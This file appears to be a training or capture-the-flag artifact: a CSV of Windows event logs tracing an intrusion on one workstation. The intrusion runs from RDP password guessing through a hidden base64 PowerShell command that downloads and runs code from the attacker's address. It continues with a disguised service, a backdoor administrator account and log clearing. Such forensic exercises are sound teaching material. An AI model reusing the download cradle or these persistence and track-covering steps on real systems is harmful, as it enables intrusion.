@@ -1,0 +1,17 @@
+RecordId,TimeCreated,EventId,Level,Provider,Computer,Account,LogonType,IpAddress,Detail,Message
+4101,2026-11-03T02:10:11.000Z,4624,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,jdoe,2,-,TargetLogonId=0x1a0f2,An account was successfully logged on. (console / normal morning login)
+4102,2026-11-03T02:14:02.000Z,4625,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,jdoe,10,10.10.14.22,Status=0xC000006D,An account failed to log on. (bad password)
+4103,2026-11-03T02:14:09.000Z,4625,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,jdoe,10,10.10.14.22,Status=0xC000006D,An account failed to log on. (bad password)
+4104,2026-11-03T02:14:15.000Z,4625,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,jdoe,10,10.10.14.22,Status=0xC000006D,An account failed to log on. (bad password)
+4105,2026-11-03T02:14:22.000Z,4625,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,jdoe,10,10.10.14.22,Status=0xC000006D,An account failed to log on. (bad password)
+4106,2026-11-03T02:14:29.000Z,4625,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,jdoe,10,10.10.14.22,Status=0xC000006D,An account failed to log on. (bad password)
+4107,2026-11-03T02:14:36.000Z,4625,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,jdoe,10,10.10.14.22,Status=0xC000006D,An account failed to log on. (bad password)
+4108,2026-11-03T02:14:43.000Z,4625,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,jdoe,10,10.10.14.22,Status=0xC000006D,An account failed to log on. (bad password)
+4109,2026-11-03T02:14:50.000Z,4625,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,jdoe,10,10.10.14.22,Status=0xC000006D,An account failed to log on. (bad password)
+4110,2026-11-03T02:15:03.000Z,4624,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,jdoe,10,10.10.14.22,TargetLogonId=0x3a5f21,An account was successfully logged on. (RDP from 10.10.14.22)
+4111,2026-11-03T02:16:10.000Z,4688,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,jdoe,,,NewProcessName=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe; CommandLine=powershell.exe -nop -w hidden -enc SUVYIChOZXctT2JqZWN0IE5ldC5XZWJDbGllbnQpLkRvd25sb2FkU3RyaW5nKCdodHRwOi8vMTAuMTAuMTQuMjIvdScpOyAjIFNFQzEwMC1XSU57ZW5jMGRlZF9wMHdlcnNoZWxsfQ==,A new process has been created.
+4112,2026-11-03T02:17:45.000Z,7045,Information,Service Control Manager,WKSTN-07.corp.local,,,,ServiceName=WinDefendUpd; ImagePath=C:\Windows\Temp\svc_update.exe,A new service was installed in the system.
+4113,2026-11-03T02:18:30.000Z,4720,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,support_adm,,,SamAccountName=support_adm,A user account was created.
+4114,2026-11-03T02:18:34.000Z,4732,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,Administrators,,,MemberName=WKSTN-07\support_adm,A member was added to a security-enabled local group. (Administrators)
+4115,2026-11-03T02:21:00.000Z,1102,Information,Microsoft-Windows-Eventlog,WKSTN-07.corp.local,support_adm,,,,The audit log was cleared. (attacker covering tracks)
+4116,2026-11-03T06:02:11.000Z,4624,Information,Microsoft-Windows-Security-Auditing,WKSTN-07.corp.local,svc_backup,4,-,TargetLogonId=0x7bb10,An account was successfully logged on. (scheduled backup task)
